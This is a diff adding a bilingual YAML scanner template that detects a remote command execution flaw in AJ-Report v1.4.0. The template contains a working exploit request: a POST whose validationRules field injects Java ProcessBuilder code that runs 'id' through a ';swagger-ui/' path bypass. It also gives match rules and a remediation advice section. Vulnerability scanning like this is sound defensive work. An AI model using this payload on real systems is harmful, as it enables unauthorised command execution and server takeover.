@@ -1,0 +1,73 @@
+Checked: false
+Id: 0
+VulnIde: vuln-Tss-0002
+CVEId: ""
+PrivilegeVuln: 0
+ScanCategory: web
+DetectMethod: real-poc
+Enabled: true
+Level: critical
+RequestConfigs:
+  - Method: POST
+    Url: /dataSetParam/verification;swagger-ui/
+    Headers: 'Content-Type: application/json;charset=UTF-8'
+    PostData: '{"ParamName":"","paramDesc":"","paramType":"","sampleItem":"1","mandatory":true,"requiredFlag":1,"validationRules":"function verification(data){a = new java.lang.ProcessBuilder(\"id\").start().getInputStream();r=new java.io.BufferedReader(new java.io.InputStreamReader(a));ss='''';while((line = r.readLine()) != null){ss+=line};return ss;}"}'
+    AdditionalParams: ""
+    Remark: 探测请求（已归一化：去掉硬编码主机与浏览器噪声头）
+    ExecuteCondition: ""
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -1
+    Target: body
+    Condition: contains_any
+    Content: |-
+      uid=
+      gid=
+    Logic: ""
+    SpecialRules: []
+TestDepth: single-domain
+Verification: unverified
+Confidence: 65
+Author: TestSecScan
+CweId: CWE-78
+CvssScore: "9.8"
+Fingerprint: ""
+Lang:
+  - java
+Tags:
+  - rce
+  - swagger
+TagStatus: auto
+TagSource: auto
+CvssVector: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: AJ-Report开源数据大屏存在远程命令执行漏洞
+    Description: |-
+      【判定依据】validationRules 参数注入 ProcessBuilder 执行 `id`，响应体出现 `uid=`/`gid=` 命令输出即判定命令执行成功（回显特征较短，命中后需人工复核）。【语料来源】https://gitee.com/anji-plus/report/issues/I9HCB2 该平台可以通过post方式在validationRules参数对应值中进行命令执行，可以获得服务器权限，登陆管理后台接管大屏。如果被不法分子利用，书写反动标语，危害后果十分严重。
+      载荷里执行的是 `id` 命令输出（uid=/gid=），响应体出现其输出特征即判定——命令执行结果回显是硬证据。
+      回显特征较短，若页面本身含相同字样可能误报（请人工复核命中证据）；目标禁用该命令/无回显时应改用反连（oob）类模版。
+    Solution: 禁止把用户输入拼接进命令执行函数（`system/exec/ProcessBuilder`）；使用参数数组形式调用、对输入做白名单校验；Web 进程降权运行。
+    AffectedProducts: 影响版本：最新版本v1.4.0；指纹：title="AJ-Report"
+  en:
+    Name: AJ-Report Open-Source Data Dashboard Remote Command Execution Vulnerability
+    Description: |-
+      Basis: injecting ProcessBuilder into validationRules and seeing `uid=` / `gid=` command output in the response confirms command execution (short echo, manual review recommended). Source: https://gitee.com/anji-plus/report/issues/I9HCB2 On this platform, command execution can be achieved via POST in the value corresponding to the validationRules parameter, which yields server privileges, allows logging into the admin console and taking over the dashboard. If exploited by malicious actors to write subversive slogans, the consequences are very serious.
+      the payload executes the `id` command (uid=/gid=); a hit is judged when the response body shows its output signatures — command output echo is hard evidence.
+      the echo signature is short; if the page itself contains the same text, false positives are possible (please manually review the hit evidence); if the target disables the command or there is no echo, switch to callback (OOB) style templates instead.
+    Solution: Never concatenate user input into command execution functions (`system/exec/ProcessBuilder`); invoke them in argument array form and whitelist-validate input; run the web process with reduced privileges.
+    AffectedProducts: 'Affected versions: latest version v1.4.0; fingerprint: title="AJ-Report"'
+PocType: yaml
+AddTime: 2026-09-20T00:00:00+08:00
+References: https://gitee.com/anji-plus/report/issues/I9HCB2
+TestConfig:
+  RequestSource: ""
+  ForceHttps: false
+  EngineNode: ""
+  RequestData: ""
+  ResponseData: ""
+PocNum: 1
+SearchText: ""
+Hash: ""
+Vip: 0
